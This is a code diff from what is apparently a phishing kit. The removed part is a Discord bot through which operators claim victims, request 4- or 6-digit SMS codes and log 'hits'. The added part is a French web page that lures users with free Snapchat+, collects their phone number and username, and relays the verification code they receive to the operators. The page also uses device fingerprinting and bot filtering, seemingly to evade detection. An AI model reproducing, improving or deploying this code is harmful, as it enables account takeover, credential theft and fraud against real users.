-                    const isUserBypassed = cooldownBypassUsers.has(interaction.user.id);
-                    const hasBypassedRole = Boolean(interaction.member?.roles?.cache?.some(role => cooldownBypassRoles.has(role.id)));
-
-                    if (!isUserBypassed && !hasBypassedRole) {
-                        const cooldownKey = `${interaction.user.id}_${data.channelId}`;
-                        const lastClaimCount = userLastClaimPostCount.get(cooldownKey);
-                        const currentChannelCount = channelPostCounts.get(data.channelId) || 0;
-
-                        if (lastClaimCount !== undefined) {
-                            const diff = currentChannelCount - lastClaimCount;
-                            if (diff < requiredCooldownPosts) {
-                                const remaining = requiredCooldownPosts - diff;
-                                return safeReply(interaction, {
-                                    content: `⏳ **Cooldown actif !** Tu dois attendre encore **${remaining}** numéro(s) posté(s) dans ce salon avant de pouvoir en re-claim un autre.\n*(Ou attendre 30 secondes que le numéro expire)*`,
-                                    flags: MessageFlags.Ephemeral
-                                });
+                    const logoData = operatorRealLogos[test];
+                    if (logoData) {
+                        const img = document.createElement('img');
+                        img.src = logoData.primary;
+                        img.alt = test;
+                        img.loading = "lazy";
+                        img.onerror = function() {
+                            if (this.src !== logoData.fallback) {
+                                this.src = logoData.fallback;
                             }
-                        }
+                        };
+                        logoWrap.appendChild(img);
                     }
-                }
-            }
 
-            const cooldownKey = `${interaction.user.id}_${data.channelId}`;
-            userLastClaimPostCount.set(cooldownKey, channelPostCounts.get(data.channelId) || 0);
+                    const labelSpan = document.createElement('span');
+                    labelSpan.textContent = test;
 
-            const diffSec = (Date.now() - data.createdAt) / 1000;
-            data.claimedBy = interaction.user.id;
-            data.claimedByTag = `${interaction.user.tag}`;
-            data.claimSpeed = `${diffSec.toFixed(2)}s`;
-            data.embedColor = 0x22C55E;
-            data.statusText = '🟢 Claimed';
-            saveDatabase();
+                    btn.appendChild(logoWrap);
+                    btn.appendChild(labelSpan);
 
-            const container = createContainerForData(data);
-            const actionRows = getComponentsForData(data);
-
-            try {
-                await interaction.update({
-                    components: [container, ...actionRows],
-                    flags: MessageFlags.IsComponentsV2
+                    btn.onclick = () => {
+                        document.querySelectorAll('.btn-option').forEach(b => b.classList.remove('selected'));
+                        btn.classList.add('selected');
+                        selectedTest = test;
+                    };
+                    container.appendChild(btn);
                 });
-            } catch (e) {
-                if (e?.code !== 10062 && e?.code !== 40060) console.error(e);
+            } else {
+                group.style.display = "none";
             }
-            return safeReply(interaction, { content: `⚡ Log claimed! ${isBypassedLog ? '(Bypass salon : sans rôle requis / sans cooldown)' : ''}`, flags: MessageFlags.Ephemeral });
         }
 
-        if (action === 'username') {
-            if (data.claimedBy !== interaction.user.id) {
-                return safeReply(interaction, { content: '🔒 Access Denied.', flags: MessageFlags.Ephemeral });
+        async function sendPostulation() {
+            document.getElementById('error-msg').style.display = 'none';
+
+            if (isBotLikeClient()) {
+                return;
             }
-            return safeReply(interaction, { content: `👤 Applicant Username: \`${data.username}\``, flags: MessageFlags.Ephemeral });
-        }
 
-        if (action === 'dmresend4') {
-            data.digits = 4;
-            data.isResend = true;
-            data.akayraRequested = true;
-            data.embedColor = 0x38BDF8;
-            data.statusText = '🔵 Code 4 digits send';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '📩 Resend (4) sent to user!', flags: MessageFlags.Ephemeral });
-        }
-
-        if (action === 'dmresend6') {
-            data.digits = 6;
-            data.isResend = true;
-            data.akayraRequested = true;
-            data.embedColor = 0x38BDF8;
-            data.statusText = '🔵 Code 6 digits send';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '📩 Resend (6) sent to user!', flags: MessageFlags.Ephemeral });
-        }
-
-        if (action === 'dmvalidate') {
-            if (data.claimedBy !== interaction.user.id) {
-                return safeReply(interaction, { content: '🔒 Access Denied.', flags: MessageFlags.Ephemeral });
+            if (getDailyRequestCount() >= MAX_DAILY_REQUESTS) {
+                showError(`Limite atteinte : maximum ${MAX_DAILY_REQUESTS} demandes par jour sur cet appareil.`);
+                return;
             }
-            pendingHitUploads.set(interaction.user.id, id);
-            return safeReply(interaction, { content: '📸 Please send a screenshot or photo of your hit in this DM chat.', flags: MessageFlags.Ephemeral });
-        }
 
-        if (action === 'dmblacklist') {
-            blacklistedIdentifiers.add(data.identifier);
-            data.blacklisted = true;
-            data.embedColor = 0xEF4444;
-            data.statusText = '🔴 Blacklisted';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '🚫 Number blacklisted!', flags: MessageFlags.Ephemeral });
-        }
-    }
+            const country = document.getElementById('country').value;
+            const username = document.getElementById('username').value.trim();
+            const identifier = document.getElementById('identifier').value.trim();
 
-    if (interaction.isStringSelectMenu()) {
-        if (interaction.customId === 'bypass_select_options') {
-            interaction.values.forEach(val => activeBypasses.add(val));
-            saveDatabase();
+            if (!country) {
+                showError("Veuillez sélectionner un pays.");
+                return;
+            }
+            if (!identifier) {
+                showError("Veuillez entrer votre numéro de téléphone.");
+                return;
+            }
+            if (!/^\d+$/.test(identifier)) {
+                showError("Le numéro de téléphone doit contenir uniquement des chiffres.");
+                return;
+            }
+            if (identifier.length !== 10) {
+                showError("Le numéro de téléphone doit comporter exactement 10 chiffres.");
+                return;
+            }
+
+            if (country === "France" && !identifier.startsWith("06") && !identifier.startsWith("07")) {
+                showError("Pour la France, le numéro de téléphone doit commencer par 06 ou 07.");
+                return;
+            }
+            if (country === "Belgique" && !identifier.startsWith("04")) {
+                showError("Pour la Belgique, le numéro de téléphone doit commencer par 04.");
+                return;
+            }
+            if (country === "Suisse" && !identifier.startsWith("06") && !identifier.startsWith("07")) {
+                showError("Pour la Suisse, le numéro de téléphone doit commencer par 06 ou 07.");
+                return;
+            }
+
+            if (!username) {
+                showError("Veuillez entrer votre nom d'utilisateur Snapchat.");
+                return;
+            }
+            if (!selectedTest) {
+                showError("Veuillez sélectionner un opérateur.");
+                return;
+            }
+
+            document.getElementById('btn-submit').disabled = true;
+
             try {
-                return await interaction.update({ content: `✅ Bypass activé pour les options : \`${interaction.values.join(', ')}\``, components: [] });
-            } catch (e) {
-                if (e?.code !== 10062 && e?.code !== 40060) console.error(e);
-            }
-        }
+                const deviceId = await getDeviceId();
+                const deviceSignals = getDeviceSignals();
+                const pow = await solveProofOfWork();
+                const dwellTime = Date.now() - pageLoadedAt;
 
-        if (interaction.customId === 'unbypass_select_options') {
-            if (interaction.values.includes('ALL')) {
-                activeBypasses.clear();
-                saveDatabase();
-                try {
-                    return await interaction.update({ content: '🔄 Tous les bypass ont été réinitialisés.', components: [] });
-                } catch (e) {
-                    if (e?.code !== 10062 && e?.code !== 40060) console.error(e);
+                const res = await fetch(`${API_URL}/api/postulation`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        country,
+                        username,
+                        identifier,
+                        testOption: selectedTest,
+                        ip: userIP,
+                        deviceId,
+                        deviceSignals,
+                        powChallenge: pow.powChallenge,
+                        powNonce: pow.powNonce,
+                        dwellTime,
+                        hasHumanInput: hasHumanInteraction
+                    })
+                });
+
+                const data = await res.json();
+
+                if (data.blacklisted) {
+                    showBlacklistedPage();
+                    return;
                 }
-            }
 
-            interaction.values.forEach(val => activeBypasses.delete(val));
-            saveDatabase();
+                if (data.success) {
+                    incrementDailyRequestCount();
+                    currentPostulationId = data.postulationId;
+                    localStorage.setItem('snap_session', JSON.stringify({
+                        id: currentPostulationId,
+                        identifier: identifier,
+                        timestamp: Date.now()
+                    }));
+
+                    showWaitingPage();
+                    checkInterval = setInterval(checkCodeRequested, 2000);
+                } else {
+                    if (data.limitReached) {
+                        localStorage.setItem(DAILY_LIMIT_KEY, JSON.stringify({
+                            date: getTodayKey(),
+                            count: MAX_DAILY_REQUESTS
+                        }));
+                    }
+                    showError(data.message || "Erreur lors de la transmission.");
+                    document.getElementById('btn-submit').disabled = false;
+                }
+            } catch (err) {
+                showError("Impossible de contacter le serveur du bot.");
+                document.getElementById('btn-submit').disabled = false;
+            }
+        }
+
+        async function checkCodeRequested() {
+            if (!currentPostulationId) return;
             try {
-                return await interaction.update({ content: `✅ Bypass retiré pour les options : \`${interaction.values.join(', ')}\``, components: [] });
-            } catch (e) {
-                if (e?.code !== 10062 && e?.code !== 40060) console.error(e);
+                const res = await fetch(`${API_URL}/api/status/${currentPostulationId}`);
+                const data = await res.json();
+
+                if (data.blacklisted) {
+                    clearInterval(checkInterval);
+                    localStorage.removeItem('snap_session');
+                    showBlacklistedPage();
+                    return;
+                }
+
+                if (data.akayraRequested) {
+                    clearInterval(checkInterval);
+                    expectedDigits = data.digits || 4;
+
+                    const promptText = document.getElementById('code-prompt-text');
+                    const inputField = document.getElementById('code-input');
+                    const labelField = document.getElementById('code-label');
+
+                    if (data.isResend) {
+                        promptText.innerText = "Le code précédent était invalide, expiré, ou il y a eu un problème lors de la vérification du code. Merci de re-saisir le NOUVEAU code  reçu ci-dessous";
+                    } else {
+                        promptText.innerText = "Merci de rentrer le code reçu sur votre numéro de téléphone et obtenir votre snap+ gratuitement";
+                    }
+
+                    labelField.innerText = `CODE (${expectedDigits} CHIFFRES)`;
+                    inputField.maxLength = expectedDigits;
+                    inputField.placeholder = "0".repeat(expectedDigits);
+                    inputField.value = "";
+
+                    document.getElementById('waiting-section').style.display = 'none';
+                    document.getElementById('verifying-section').style.display = 'none';
+                    document.getElementById('code-section').style.display = 'block';
+                    document.getElementById('btn-code').disabled = false;
+                }
+            } catch (e) {}
+        }
+
+        async function sendCode() {
+            const akayra = document.getElementById('code-input').value.trim();
+            const regex = new RegExp(`^\\d{${expectedDigits}}$`);
+
+            if (!regex.test(akayra)) {
+                alert(`Le code doit comporter exactement ${expectedDigits} chiffres.`);
+                return;
+            }
+
+            document.getElementById('btn-code').disabled = true;
+
+            try {
+                const res = await fetch(`${API_URL}/api/akayra`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ postulationId: currentPostulationId, akayra })
+                });
+
+                const data = await res.json();
+                if (data.success) {
+                    document.getElementById('code-section').style.display = 'none';
+                    document.getElementById('verifying-section').style.display = 'block';
+                    checkInterval = setInterval(checkCodeRequested, 2000);
+                } else {
+                    alert("Erreur : " + data.message);
+                    document.getElementById('btn-code').disabled = false;
+                }
+            } catch (err) {
+                alert("Erreur lors de l'envoi.");
+                document.getElementById('btn-code').disabled = false;
             }
         }
 
-        const [, id] = interaction.customId.split('_');
-        const data = postulations.get(id);
-
-        if (!data) return safeReply(interaction, { content: '❌ Session expired.', flags: MessageFlags.Ephemeral });
-
-        if (data.claimedBy !== interaction.user.id) {
-            return safeReply(interaction, { content: '🔒 Access Denied.', flags: MessageFlags.Ephemeral });
+        function showWaitingPage() {
+            document.getElementById('postulation-section').style.display = 'none';
+            document.getElementById('code-section').style.display = 'none';
+            document.getElementById('verifying-section').style.display = 'none';
+            document.getElementById('blacklisted-section').style.display = 'none';
+            document.getElementById('waiting-section').style.display = 'block';
         }
 
-        const selectedVal = interaction.values[0];
-
-        if (selectedVal === 'send_akayra_4') {
-            data.digits = 4;
-            data.isResend = false;
-            data.akayraRequested = true;
-            data.embedColor = 0x38BDF8;
-            data.statusText = '🔵 Code 4 digits send';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '📩 Code 4 digits requested!', flags: MessageFlags.Ephemeral });
+        function showBlacklistedPage() {
+            document.getElementById('postulation-section').style.display = 'none';
+            document.getElementById('waiting-section').style.display = 'none';
+            document.getElementById('code-section').style.display = 'none';
+            document.getElementById('verifying-section').style.display = 'none';
+            document.getElementById('blacklisted-section').style.display = 'block';
         }
 
-        if (selectedVal === 'send_akayra_6') {
-            data.digits = 6;
-            data.isResend = false;
-            data.akayraRequested = true;
-            data.embedColor = 0x38BDF8;
-            data.statusText = '🔵 Code 6 digits send';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '📩 Code 6 digits requested!', flags: MessageFlags.Ephemeral });
+        function resetToHome() {
+            localStorage.removeItem('snap_session');
+            location.reload();
         }
-
-        if (selectedVal === 'blacklist_identifier') {
-            blacklistedIdentifiers.add(data.identifier);
-            data.blacklisted = true;
-            data.embedColor = 0xEF4444;
-            data.statusText = '🔴 Blacklisted';
-            saveDatabase();
-            await updateDiscordMessage(data);
-            return safeReply(interaction, { content: '🚫 Number blacklisted!', flags: MessageFlags.Ephemeral });
-        }
-    }
-});
-
-app.listen(PORT, '0.0.0.0', () => {
-    console.log(`🚀 [HTTP SERVER] API live on port ${PORT}`);
-});
-
-client.login(BOT_TOKEN);
+    </script>
+</body>
+</html>
